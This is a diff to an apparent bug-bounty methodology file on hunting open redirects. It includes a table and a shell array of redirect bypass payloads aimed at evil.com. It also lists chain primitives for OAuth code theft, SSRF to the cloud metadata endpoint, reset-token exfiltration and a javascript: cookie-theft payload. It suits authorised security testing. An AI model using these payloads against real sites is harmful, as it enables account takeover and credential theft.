@@ -61,7 +61,7 @@ Open redirect alone is Low. Chained to OAuth = Critical (ATO).
 | Basic | `https://evil.com` |
 | Protocol relative | `//evil.com` |
 | Backslash bypass | `/\\evil.com` |
-| At-sign confusion | `https://<EMAIL-REDACTED>` |
+| At-sign confusion | `https://target.com@evil.com` |
 | Double slash | `//evil.com/%2F..` |
 | URL encoding | `%2Fevil.com` |
 | Null byte | `evil.com%00target.com` |
@@ -120,7 +120,7 @@ PAYLOADS=(
   "https://evil.com"
   "//evil.com"
   "/\\evil.com"
-  "https://$<EMAIL-REDACTED>"
+  "https://$TARGET@evil.com"
   "https://evil.com%23.$TARGET"
   "https://evil.com%09"
 )
@@ -228,7 +228,7 @@ All 3 tests verify the skill is properly structured and ready for use.
 
 - **`hunt-oauth`** — Open redirect on an OAuth `redirect_uri` turns a Low finding into Critical ATO. Chain primitive: `redirect_uri=https://target.com/redirect?url=https://evil.com` → auth code lands on evil.com → exchange for token → ATO.
 - **`hunt-ssrf`** — If the 302 redirect is followed *server-side* (image proxy, link preview), open redirect becomes SSRF. Chain primitive: server-side URL fetcher follows 302 from attacker host to `http://[REDACTED_IP]/latest/meta-data/` → cloud creds.
-- **`hunt-ato`** — Password reset links that include an open redirect in the return URL leak the token. Chain primitive: reset email contains `https://target.com/reset?token=<REDACTED> → token exfil via Referer or redirect.
+- **`hunt-ato`** — Password reset links that include an open redirect in the return URL leak the token. Chain primitive: reset email contains `https://target.com/reset?token=X&redirect=https://evil.com` → token exfil via Referer or redirect.
 - **`hunt-xss`** — `javascript:` protocol in redirect parameters creates a single-click XSS. Chain primitive: `?redirect=javascript:alert(document.cookie)` → session cookie theft without server-side injection.
 - **`hunt-host-header`** — Open redirect via Host header injection overlaps with this class. Chain primitive: Host: evil.com → server builds redirect Location from Host → victim redirected to attacker host.
 - **`security-arsenal`** — Load the Open Redirect Bypass Table: protocol-relative `//evil.com`, backslash `\\evil.com`, at-sign `@evil.com`, double-slash encoding, null byte, whitespace injection, data: URI.
